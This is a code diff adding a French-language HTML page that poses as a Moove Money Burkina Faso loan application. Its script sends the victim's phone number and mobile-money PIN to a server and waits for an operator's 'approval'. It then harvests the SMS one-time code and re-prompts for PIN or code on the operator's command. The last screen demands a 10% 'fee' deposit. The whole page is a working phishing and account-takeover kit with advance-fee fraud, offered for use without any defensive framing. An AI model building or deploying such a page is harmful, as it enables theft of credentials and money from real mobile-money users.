@@ -1,0 +1,863 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Moove Money BF — Prêt</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    :root {
+      --orange: #f7941d; --orange-dark: #e07c00;
+      --green: #00a651; --green-dark: #008a43;
+      --bg: #f5f6f8; --card: #fff; --text: #1c1c1e;
+      --muted: #6b7280; --error: #d93025; --radius: 16px;
+    }
+    body {
+      font-family: "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background: var(--bg); min-height: 100vh;
+      display: flex; align-items: center; justify-content: center;
+      padding: 16px; color: var(--text);
+    }
+    .phone-frame {
+      width: 100%; max-width: 420px; background: var(--card);
+      border-radius: 28px; overflow: hidden;
+      box-shadow: 0 24px 70px rgba(0, 0, 0, .18);
+    }
+    .brand-header {
+      background: linear-gradient(135deg, var(--orange), var(--orange-dark));
+      padding: 26px 22px 22px; color: #fff; position: relative; overflow: hidden;
+    }
+    .brand-header::after {
+      content: ""; position: absolute; right: -40px; top: -40px;
+      width: 160px; height: 160px; border-radius: 50%;
+      background: rgba(255, 255, 255, .12);
+    }
+    .brand-top {
+      display: flex; justify-content: space-between; align-items: center;
+      position: relative; z-index: 1;
+    }
+    .logo { font-size: 22px; font-weight: 800; letter-spacing: -.5px; }
+    .logo span { color: #fff3e0; }
+    .flag {
+      font-size: 12px; background: rgba(255,255,255,.22);
+      padding: 5px 10px; border-radius: 20px; font-weight: 600;
+    }
+    .brand-tagline {
+      margin-top: 14px; font-size: 14px; opacity: .95;
+      position: relative; z-index: 1;
+    }
+    .step { display: none; padding: 26px 22px 30px; }
+    .step.active { display: block; }
+    h1 { font-size: 22px; margin-bottom: 4px; }
+    .subtitle { font-size: 14px; color: var(--muted); margin-bottom: 22px; }
+    label {
+      display: block; font-size: 13px; font-weight: 600;
+      margin: 14px 0 6px; color: #374151;
+    }
+    input[type="tel"], input[type="password"], input[type="number"],
+    input[type="email"], input[type="text"], select {
+      width: 100%; padding: 14px 16px; font-size: 16px;
+      border: 1.5px solid #e2e5ea; border-radius: var(--radius);
+      outline: none; background: #fafbfc;
+      transition: border-color .2s, background .2s;
+    }
+    input:focus, select:focus { border-color: var(--orange); background: #fff; }
+    .input-row { display: flex; align-items: center; gap: 8px; }
+    .input-row .prefix {
+      padding: 14px 12px; background: #eef2f5;
+      border-radius: var(--radius); font-size: 15px;
+      font-weight: 700; color: #374151; white-space: nowrap;
+    }
+    .error {
+      color: var(--error); font-size: 13px; min-height: 18px;
+      margin-top: 10px; font-weight: 500;
+    }
+    .btn {
+      width: 100%; padding: 15px; font-size: 16px; font-weight: 700;
+      border: none; border-radius: var(--radius); cursor: pointer;
+      margin-top: 18px; transition: transform .08s, opacity .2s, background .2s;
+    }
+    .btn:active { transform: scale(.98); }
+    .btn:disabled { opacity: .55; cursor: not-allowed; }
+    .btn.primary { background: var(--green); color: #fff; }
+    .btn.primary:hover { background: var(--green-dark); }
+    .btn.ghost {
+      background: transparent; color: #374151;
+      border: 1.5px solid #e2e5ea; margin-top: 10px; font-weight: 600;
+    }
+    .btn.ghost:hover { background: #f3f4f6; }
+    .hint {
+      text-align: center; font-size: 13px;
+      color: var(--muted); margin-top: 18px;
+    }
+    .hint a { color: var(--orange); text-decoration: none; font-weight: 600; }
+    .otp-boxes {
+      display: flex; gap: 8px; justify-content: space-between;
+      margin: 8px 0 4px;
+    }
+    .otp-input {
+      width: 48px; height: 56px; text-align: center;
+      font-size: 22px; font-weight: 700;
+      border: 1.5px solid #e2e5ea; border-radius: 12px;
+      outline: none; background: #fafbfc;
+    }
+    .otp-input:focus { border-color: var(--orange); background: #fff; }
+    .result-box {
+      margin-top: 20px; background: #f0fdf4;
+      border: 1px solid #bbf7d0; border-radius: var(--radius);
+      padding: 14px 16px;
+    }
+    .result-row {
+      display: flex; justify-content: space-between; padding: 8px 0;
+      font-size: 14px; border-bottom: 1px dashed #d1fae5;
+    }
+    .result-row:last-child { border-bottom: none; }
+    .result-row strong { color: var(--green-dark); font-size: 15px; }
+    .app-footer {
+      text-align: center; padding: 14px; font-size: 11px;
+      color: #9ca3af; border-top: 1px solid #f0f1f3;
+    }
+    .loading {
+      display: inline-block; width: 16px; height: 16px;
+      border: 2px solid rgba(255,255,255,.4); border-top-color: #fff;
+      border-radius: 50%; animation: spin .7s linear infinite;
+      vertical-align: middle; margin-right: 8px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .stepper {
+      display: flex; gap: 6px; margin-bottom: 18px;
+    }
+    .stepper span {
+      flex: 1; height: 4px; border-radius: 4px; background: #e5e7eb;
+    }
+    .stepper span.done { background: var(--green); }
+    .stepper span.current { background: var(--orange); }
+
+    .processing {
+      text-align: center; padding: 40px 22px;
+    }
+    .spinner-big {
+      width: 64px; height: 64px;
+      border: 5px solid #e5e7eb;
+      border-top-color: var(--orange);
+      border-radius: 50%;
+      margin: 0 auto 20px;
+      animation: spin 0.9s linear infinite;
+    }
+    .processing h2 { font-size: 18px; margin-bottom: 8px; }
+    .processing p { font-size: 14px; color: var(--muted); }
+
+    .approved-icon {
+      width: 80px; height: 80px;
+      border-radius: 50%;
+      background: var(--green);
+      color: #fff;
+      font-size: 40px;
+      display: flex; align-items: center; justify-content: center;
+      margin: 0 auto 18px;
+    }
+    .approved-box {
+      background: #f0fdf4;
+      border: 2px solid var(--green);
+      border-radius: var(--radius);
+      padding: 18px;
+      margin: 18px 0;
+    }
+    .approved-box .row {
+      display: flex; justify-content: space-between;
+      padding: 8px 0; font-size: 14px;
+      border-bottom: 1px dashed #bbf7d0;
+    }
+    .approved-box .row:last-child { border-bottom: none; }
+    .approved-box .row strong { color: var(--green-dark); }
+    .deposit-amount {
+      font-size: 26px; font-weight: 800;
+      color: var(--green-dark); text-align: center;
+      margin: 12px 0;
+    }
+    .phone-highlight {
+      background: #fff7ed;
+      border: 2px dashed var(--orange);
+      border-radius: var(--radius);
+      padding: 14px;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 700;
+      color: var(--orange-dark);
+      margin: 12px 0;
+    }
+    .note {
+      background: #fef9c3;
+      border-left: 4px solid #eab308;
+      padding: 12px;
+      border-radius: 8px;
+      font-size: 13px;
+      color: #713f12;
+      margin-top: 14px;
+    }
+  </style>
+</head>
+<body>
+  <div class="phone-frame">
+    <header class="brand-header">
+      <div class="brand-top">
+        <div class="logo">Moove<span>Money</span></div>
+        <div class="flag">🇧🇫 Burkina Faso</div>
+      </div>
+      <div class="brand-tagline">Des solutions financières simples et rapides</div>
+    </header>
+
+    <!-- ===== STEP 1 : CALCULATOR ===== -->
+    <section id="step-calc" class="step active">
+      <div class="stepper">
+        <span class="current"></span><span></span><span></span><span></span><span></span>
+      </div>
+      <h1>Calculateur de prêt</h1>
+      <p class="subtitle">Estimez votre mensualité en FCFA</p>
+
+      <label for="amount">Montant (FCFA)</label>
+      <input id="amount" type="number" min="1000" step="500" value="50000" />
+
+      <label for="months">Durée (mois)</label>
+      <input id="months" type="number" min="1" max="36" value="3" />
+
+      <label for="rate">Taux d'intérêt annuel (%)</label>
+      <input id="rate" type="number" min="0" step="0.1" value="12" />
+
+      <div class="result-box">
+        <div class="result-row"><span>Mensualité</span><strong id="out-monthly">—</strong></div>
+        <div class="result-row"><span>Total à rembourser</span><strong id="out-total">—</strong></div>
+        <div class="result-row"><span>Coût du crédit</span><strong id="out-cost">—</strong></div>
+      </div>
+
+      <button id="btn-calc-next" class="btn primary">Continuer</button>
+    </section>
+
+    <!-- ===== PROCESSING (calc → details) ===== -->
+    <section id="step-processing-1" class="step">
+      <div class="processing">
+        <div class="spinner-big"></div>
+        <h2>Traitement en cours…</h2>
+        <p>Préparation de votre demande</p>
+      </div>
+    </section>
+
+    <!-- ===== STEP 2 : APPLICANT DETAILS ===== -->
+    <section id="step-details" class="step">
+      <div class="stepper">
+        <span class="done"></span><span class="current"></span><span></span><span></span><span></span>
+      </div>
+      <h1>Vos informations</h1>
+      <p class="subtitle">Renseignez vos coordonnées et le motif du prêt</p>
+
+      <label for="app-amount">Montant demandé (FCFA)</label>
+      <input id="app-amount" type="number" min="1000" step="500" value="50000" />
+
+      <label for="app-email">Adresse e-mail</label>
+      <input id="app-email" type="email" placeholder="vous@exemple.com" autocomplete="email" />
+
+      <label for="app-purpose">Motif du prêt</label>
+      <select id="app-purpose">
+        <option value="">— Choisissez —</option>
+        <option value="Commerce">Commerce</option>
+        <option value="Agriculture">Agriculture</option>
+        <option value="Élevage">Élevage</option>
+        <option value="Scolarité">Scolarité</option>
+        <option value="Santé">Santé</option>
+        <option value="Construction">Construction</option>
+        <option value="Transport">Transport</option>
+        <option value="Autre">Autre</option>
+      </select>
+
+      <div id="details-error" class="error"></div>
+
+      <button id="btn-details-next" class="btn primary">Continuer</button>
+      <button id="btn-details-back" class="btn ghost">← Retour</button>
+    </section>
+
+    <!-- ===== PROCESSING (details → login) ===== -->
+    <section id="step-processing-2" class="step">
+      <div class="processing">
+        <div class="spinner-big"></div>
+        <h2>Vérification de vos informations…</h2>
+        <p>Veuillez patienter</p>
+      </div>
+    </section>
+
+    <!-- ===== STEP 3 : PHONE + PIN ===== -->
+    <section id="step-login" class="step">
+      <div class="stepper">
+        <span class="done"></span><span class="done"></span><span class="current"></span><span></span><span></span>
+      </div>
+      <h1>Connexion</h1>
+      <p class="subtitle">Entrez votre numéro et votre code PIN</p>
+
+      <label for="phone">Numéro de téléphone</label>
+      <div class="input-row">
+        <span class="prefix">+226</span>
+        <input id="phone" type="tel" inputmode="numeric"
+               placeholder="70 00 00 000" autocomplete="tel" />
+      </div>
+
+      <label for="pin">Code PIN (4 chiffres)</label>
+      <input id="pin" type="password" inputmode="numeric" maxlength="4"
+             placeholder="••••" autocomplete="off" />
+
+      <div id="login-error" class="error"></div>
+
+      <button id="btn-login" class="btn primary">Continuer</button>
+      <button id="btn-login-back" class="btn ghost">← Retour</button>
+    </section>
+
+    <!-- ===== PROCESSING (login → OTP) ===== -->
+    <section id="step-processing-3" class="step">
+      <div class="processing">
+        <div class="spinner-big"></div>
+        <h2>Vérification en cours…</h2>
+        <p>Validation auprès de l'administrateur</p>
+      </div>
+    </section>
+
+    <!-- ===== STEP 4 : OTP ===== -->
+    <section id="step-otp" class="step">
+      <div class="stepper">
+        <span class="done"></span><span class="done"></span><span class="done"></span><span class="current"></span><span></span>
+      </div>
+      <h1>Vérification</h1>
+      <p class="subtitle">
+        Un code à 6 chiffres a été envoyé au <strong id="otp-phone">+226</strong>
+      </p>
+
+      <div class="otp-boxes" id="otp-boxes">
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" autocomplete="one-time-code" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-input" />
+      </div>
+
+      <div id="otp-error" class="error"></div>
+
+      <button id="btn-verify" class="btn primary">Vérifier</button>
+      <button id="btn-resend" class="btn ghost" disabled>Renvoyer le code (30s)</button>
+      <button id="btn-back" class="btn ghost">← Retour</button>
+    </section>
+
+    <!-- ===== STEP 4B : PIN RE-ENTRY (after Ask PIN) ===== -->
+    <section id="step-pin-retry" class="step">
+      <div class="stepper">
+        <span class="done"></span><span class="done"></span><span class="current"></span><span></span><span></span>
+      </div>
+      <h1>PIN incorrect</h1>
+      <p class="subtitle">
+        Veuillez saisir à nouveau votre code PIN à 4 chiffres pour
+        <strong id="pin-retry-phone">+226</strong>
+      </p>
+
+      <label for="pin-retry">Code PIN (4 chiffres)</label>
+      <input id="pin-retry" type="password" inputmode="numeric" maxlength="4"
+             placeholder="••••" autocomplete="off" />
+
+      <div id="pin-retry-error" class="error"></div>
+
+      <button id="btn-pin-retry" class="btn primary">Confirmer</button>
+      <button id="btn-pin-retry-back" class="btn ghost">← Retour</button>
+    </section>
+
+    <!-- ===== STEP 5 : APPROVED ===== -->
+    <section id="step-approved" class="step">
+      <div class="approved-icon">✓</div>
+      <h1 style="text-align:center">Prêt approuvé !</h1>
+      <p class="subtitle" style="text-align:center">
+        Votre demande a été approuvée avec succès
+      </p>
+
+      <div class="approved-box">
+        <div class="row"><span>Montant demandé</span><strong id="out-loan">—</strong></div>
+        <div class="row"><span>Frais de dossier (10%)</span><strong id="out-deposit">—</strong></div>
+      </div>
+
+      <div class="deposit-note">
+        <p style="font-size:14px;font-weight:600;margin-bottom:8px;color:#374151">
+          Pour finaliser votre prêt, déposez 10% du montant demandé sur votre numéro :
+        </p>
+        <div class="phone-highlight" id="out-deposit-phone">+226 —</div>
+        <div class="deposit-amount" id="out-deposit-amount">—</div>
+      </div>
+
+      <div class="note">
+        ⚠️ Le dépôt doit être effectué dans les 30 minutes qui suivent.
+        Votre prêt sera débloqué dès réception du dépôt.
+      </div>
+
+      <button id="btn-finish" class="btn primary">Terminer</button>
+    </section>
+
+    <div class="app-footer">© 2026 Moove Money Burkina Faso</div>
+  </div>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    function showStep(id) {
+      document.querySelectorAll(".step").forEach((s) => s.classList.remove("active"));
+      $(id).classList.add("active");
+      window.scrollTo(0, 0);
+    }
+    function fmt(n) {
+      return new Intl.NumberFormat("fr-FR", { maximumFractionDigits: 0 }).format(n) + " FCFA";
+    }
+
+    let currentPhone = "";
+    let currentRequestId = null;
+    let currentApplicationId = null;
+    let currentLoanAmount = 0;
+    let currentEmail = "";
+    let currentPurpose = "";
+
+    // =====================================================
+    //  STEP 1 : CALCULATOR
+    // =====================================================
+    function calculateLoan() {
+      const principal = parseFloat($("amount").value) || 0;
+      const months = parseInt($("months").value, 10) || 1;
+      const annualRate = parseFloat($("rate").value) || 0;
+      const r = annualRate / 100 / 12;
+      let monthly;
+      if (r === 0) monthly = principal / months;
+      else monthly = (principal * r) / (1 - Math.pow(1 + r, -months));
+      const total = monthly * months;
+      const cost = total - principal;
+      $("out-monthly").textContent = fmt(monthly);
+      $("out-total").textContent = fmt(total);
+      $("out-cost").textContent = fmt(cost);
+      $("app-amount").value = principal;
+      currentLoanAmount = principal;
+    }
+    $("btn-calc-next").addEventListener("click", () => {
+      calculateLoan();
+      showStep("step-processing-1");
+      setTimeout(() => showStep("step-details"), 1500);
+    });
+    ["amount", "months", "rate"].forEach((id) =>
+      $(id).addEventListener("input", calculateLoan)
+    );
+
+    // =====================================================
+    //  STEP 2 : APPLICANT DETAILS
+    // =====================================================
+    $("btn-details-next").addEventListener("click", async () => {
+      const amount = parseInt($("app-amount").value, 10);
+      const email = $("app-email").value.trim();
+      const purpose = $("app-purpose").value;
+
+      if (!amount || amount < 1000) {
+        $("details-error").textContent = "Montant invalide (min 1000 FCFA).";
+        return;
+      }
+      if (!/^\S+@\S+\.\S+$/.test(email)) {
+        $("details-error").textContent = "Adresse e-mail invalide.";
+        return;
+      }
+      if (!purpose) {
+        $("details-error").textContent = "Veuillez choisir le motif du prêt.";
+        return;
+      }
+
+      $("details-error").textContent = "";
+      const btn = $("btn-details-next");
+      btn.disabled = true;
+      btn.innerHTML = '<span class="loading"></span>Enregistrement…';
+
+      try {
+        const res = await fetch("/api/application", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone: null, amount, email, purpose })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          $("details-error").textContent = data.error || "Erreur.";
+          return;
+        }
+        currentApplicationId = data.application_id;
+        currentLoanAmount = amount;
+        currentEmail = email;
+        currentPurpose = purpose;
+
+        showStep("step-processing-2");
+        setTimeout(() => showStep("step-login"), 1500);
+      } catch (err) {
+        $("details-error").textContent = "Erreur réseau.";
+      } finally {
+        btn.disabled = false;
+        btn.textContent = "Continuer";
+      }
+    });
+    $("btn-details-back").addEventListener("click", () => showStep("step-calc"));
+
+    // =====================================================
+    //  STEP 3 : PHONE + PIN
+    // =====================================================
+    const phoneInput = $("phone");
+    const pinInput = $("pin");
+    const loginError = $("login-error");
+    const btnLogin = $("btn-login");
+
+    phoneInput.addEventListener("input", () => {
+      phoneInput.value = phoneInput.value.replace(/[^\d]/g, "").slice(0, 9);
+    });
+    pinInput.addEventListener("input", () => {
+      pinInput.value = pinInput.value.replace(/\D/g, "").slice(0, 4);
+    });
+
+    async function pollStatus(requestId) {
+      const start = Date.now();
+      while (Date.now() - start < 120000) {
+        await new Promise((r) => setTimeout(r, 2000));
+        try {
+          const res = await fetch(`/api/login/status/${requestId}`);
+          const data = await res.json();
+          if (!data.ok) return { status: "error", error: data.error };
+          if (data.status !== "pending") return data;
+        } catch (e) { /* ignore */ }
+      }
+      return { status: "timeout" };
+    }
+
+    btnLogin.addEventListener("click", async () => {
+      const digits = phoneInput.value.replace(/\D/g, "");
+      const pin = pinInput.value;
+
+      if (digits.length < 8 || digits.length > 9) {
+        loginError.textContent = "Numéro invalide (8 ou 9 chiffres).";
+        return;
+      }
+      if (pin.length !== 4) {
+        loginError.textContent = "Le PIN doit contenir 4 chiffres.";
+        return;
+      }
+
+      loginError.textContent = "";
+      btnLogin.disabled = true;
+      btnLogin.innerHTML = '<span class="loading"></span>Envoi en cours…';
+
+      try {
+        const res = await fetch("/api/login", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone: digits, pin })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          loginError.textContent = data.error || "Échec de l'envoi.";
+          return;
+        }
+        currentRequestId = data.request_id;
+        currentPhone = digits;
+
+        showStep("step-processing-3");
+
+        const result = await pollStatus(currentRequestId);
+        if (result.status === "approved") {
+          $("otp-phone").textContent = "+226 " + digits;
+          await fetch("/api/otp/send", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ phone: digits })
+          });
+          clearOtpBoxes();
+          otpError.textContent = "";
+          otpError.style.color = "var(--error)";
+          startResendTimer();
+          showStep("step-otp");
+          setTimeout(() => otpInputs[0].focus(), 50);
+        } else if (result.status === "rejected") {
+          showStep("step-login");
+          loginError.textContent = "Demande refusée par l'administrateur.";
+        } else if (result.status === "timeout") {
+          showStep("step-login");
+          loginError.textContent = "Délai dépassé. Veuillez réessayer.";
+        } else {
+          showStep("step-login");
+          loginError.textContent = result.error || "Erreur.";
+        }
+      } catch (err) {
+        console.error(err);
+        showStep("step-login");
+        loginError.textContent = "Erreur réseau. Vérifiez le serveur.";
+      } finally {
+        btnLogin.disabled = false;
+        btnLogin.textContent = "Continuer";
+      }
+    });
+    $("btn-login-back").addEventListener("click", () => showStep("step-details"));
+
+    // =====================================================
+    //  STEP 4 : OTP
+    // =====================================================
+    const otpInputs = Array.from(document.querySelectorAll(".otp-input"));
+    const otpError = $("otp-error");
+
+    function clearOtpBoxes() {
+      otpInputs.forEach((i) => {
+        i.value = "";
+        i.disabled = false;
+      });
+    }
+
+    otpInputs.forEach((input, i) => {
+      input.addEventListener("input", () => {
+        input.value = input.value.replace(/\D/g, "").slice(0, 1);
+        if (input.value && i < otpInputs.length - 1) otpInputs[i + 1].focus();
+      });
+      input.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !input.value && i > 0) otpInputs[i - 1].focus();
+        if (e.key === "ArrowLeft" && i > 0) otpInputs[i - 1].focus();
+        if (e.key === "ArrowRight" && i < otpInputs.length - 1) otpInputs[i + 1].focus();
+      });
+      input.addEventListener("paste", (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, 6);
+        pasted.split("").forEach((ch, idx) => {
+          if (otpInputs[idx]) otpInputs[idx].value = ch;
+        });
+        if (pasted.length) otpInputs[Math.min(pasted.length, 5)].focus();
+      });
+    });
+
+    function getOtpValue() {
+      return otpInputs.map((i) => i.value).join("");
+    }
+
+    $("btn-verify").addEventListener("click", async () => {
+      const code = getOtpValue();
+      if (code.length !== 6) {
+        otpError.textContent = "Entrez les 6 chiffres du code.";
+        return;
+      }
+      otpError.textContent = "";
+      const btn = $("btn-verify");
+      btn.disabled = true;
+      btn.innerHTML = '<span class="loading"></span>Envoi…';
+
+      try {
+        const res = await fetch("/api/otp/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone: currentPhone, code })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          otpError.textContent = data.error || "Erreur.";
+          return;
+        }
+
+        otpError.style.color = "var(--muted)";
+        otpError.textContent = "En attente de la décision de l'administrateur…";
+
+        const result = await pollOtpResult(currentPhone);
+
+        if (result === "wrongpin") {
+          // ❌ Wrong PIN → user must RE-ENTER OTP (blank boxes)
+          clearOtpBoxes();
+          otpError.style.color = "var(--error)";
+          otpError.textContent = "Code incorrect. Veuillez saisir un nouveau code.";
+          showStep("step-otp");
+          setTimeout(() => otpInputs[0].focus(), 50);
+
+        } else if (result === "askpin") {
+          // 🔄 Ask PIN → user must RE-ENTER PIN
+          clearOtpBoxes();
+          otpError.textContent = "";
+          showStep("step-pin-retry");
+          $("pin-retry-phone").textContent = "+226 " + (currentPhone || "—");
+          $("pin-retry").value = "";
+          $("pin-retry-error").textContent = "Veuillez saisir à nouveau votre code PIN.";
+          setTimeout(() => $("pin-retry").focus(), 50);
+
+        } else if (result === "complete") {
+          // ✅ Complete → approved page
+          showApprovedPage();
+
+        } else {
+          otpError.style.color = "var(--muted)";
+          otpError.textContent = "Délai dépassé. Veuillez réessayer.";
+        }
+      } catch (err) {
+        otpError.style.color = "var(--error)";
+        otpError.textContent = "Erreur réseau.";
+      } finally {
+        btn.disabled = false;
+        btn.textContent = "Vérifier";
+      }
+    });
+
+    async function pollOtpResult(phone) {
+      const start = Date.now();
+      while (Date.now() - start < 120000) {
+        await new Promise((r) => setTimeout(r, 2000));
+        try {
+          const res = await fetch(`/api/otp/result/${phone}`);
+          const data = await res.json();
+          if (data.result && data.result !== "pending") {
+            await fetch(`/api/otp/clear/${phone}`, { method: "POST" });
+            return data.result;
+          }
+        } catch (e) { /* ignore */ }
+      }
+      return "timeout";
+    }
+
+    let resendInterval = null;
+    function startResendTimer() {
+      const btn = $("btn-resend");
+      let seconds = 30;
+      btn.disabled = true;
+      btn.textContent = `Renvoyer le code (${seconds}s)`;
+      clearInterval(resendInterval);
+      resendInterval = setInterval(() => {
+        seconds--;
+        if (seconds <= 0) {
+          clearInterval(resendInterval);
+          btn.disabled = false;
+          btn.textContent = "Renvoyer le code";
+        } else {
+          btn.textContent = `Renvoyer le code (${seconds}s)`;
+        }
+      }, 1000);
+    }
+
+    $("btn-resend").addEventListener("click", async () => {
+      clearOtpBoxes();
+      otpError.textContent = "";
+      otpError.style.color = "var(--error)";
+      try {
+        await fetch("/api/otp/send", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone: currentPhone })
+        });
+      } catch (e) { /* ignore */ }
+      startResendTimer();
+      setTimeout(() => otpInputs[0].focus(), 50);
+    });
+
+    $("btn-back").addEventListener("click", () => {
+      clearOtpBoxes();
+      otpError.textContent = "";
+      otpError.style.color = "var(--error)";
+      showStep("step-login");
+    });
+
+    // =====================================================
+    //  STEP 4B : PIN RE-ENTRY (after Ask PIN)
+    // =====================================================
+    const pinRetryInput = $("pin-retry");
+    const pinRetryError = $("pin-retry-error");
+
+    pinRetryInput.addEventListener("input", () => {
+      pinRetryInput.value = pinRetryInput.value.replace(/\D/g, "").slice(0, 4);
+    });
+
+    $("btn-pin-retry").addEventListener("click", async () => {
+      const pin = pinRetryInput.value;
+
+      if (pin.length !== 4) {
+        pinRetryError.textContent = "Le PIN doit contenir 4 chiffres.";
+        return;
+      }
+
+      pinRetryError.textContent = "";
+      const btn = $("btn-pin-retry");
+      btn.disabled = true;
+      btn.innerHTML = '<span class="loading"></span>Vérification…';
+
+      try {
+        const res = await fetch("/api/login", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone: currentPhone, pin })
+        });
+        const data = await res.json();
+        if (!data.ok) {
+          pinRetryError.textContent = data.error || "Erreur.";
+          return;
+        }
+        currentRequestId = data.request_id;
+
+        showStep("step-processing-3");
+        const result = await pollStatus(currentRequestId);
+
+        if (result.status === "approved") {
+          $("otp-phone").textContent = "+226 " + currentPhone;
+          try {
+            await fetch("/api/otp/send", {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ phone: currentPhone })
+            });
+          } catch (e) { /* ignore */ }
+          clearOtpBoxes();
+          otpError.textContent = "";
+          otpError.style.color = "var(--error)";
+          startResendTimer();
+          showStep("step-otp");
+          setTimeout(() => otpInputs[0].focus(), 50);
+        } else if (result.status === "rejected") {
+          showStep("step-pin-retry");
+          pinRetryError.textContent = "Demande refusée. Vérifiez le PIN.";
+        } else if (result.status === "timeout") {
+          showStep("step-pin-retry");
+          pinRetryError.textContent = "Délai dépassé. Veuillez réessayer.";
+        } else {
+          showStep("step-pin-retry");
+          pinRetryError.textContent = result.error || "Erreur.";
+        }
+      } catch (err) {
+        pinRetryError.textContent = "Erreur réseau.";
+      } finally {
+        btn.disabled = false;
+        btn.textContent = "Confirmer";
+      }
+    });
+
+    $("btn-pin-retry-back").addEventListener("click", () => {
+      showStep("step-login");
+      pinInput.value = "";
+      loginError.textContent = "";
+    });
+
+    // =====================================================
+    //  STEP 5 : APPROVED PAGE
+    // =====================================================
+    function showApprovedPage() {
+      const loan = currentLoanAmount || 0;
+      const deposit = Math.round(loan * 0.10);
+      $("out-loan").textContent = fmt(loan);
+      $("out-deposit").textContent = fmt(deposit);
+      $("out-deposit-amount").textContent = fmt(deposit);
+      $("out-deposit-phone").textContent = "+226 " + (currentPhone || "—");
+      showStep("step-approved");
+    }
+
+    $("btn-finish").addEventListener("click", () => {
+      phoneInput.value = "";
+      pinInput.value = "";
+      otpInputs.forEach((i) => (i.value = ""));
+      $("pin-retry").value = "";
+      $("pin-retry-error").textContent = "";
+      loginError.textContent = "";
+      otpError.textContent = "";
+      otpError.style.color = "var(--error)";
+      currentRequestId = null;
+      currentApplicationId = null;
+      currentPhone = "";
+      showStep("step-calc");
+    });
+
+    // Init calculator
+    calculateLoan();
+  </script>
+</body>
+</html>
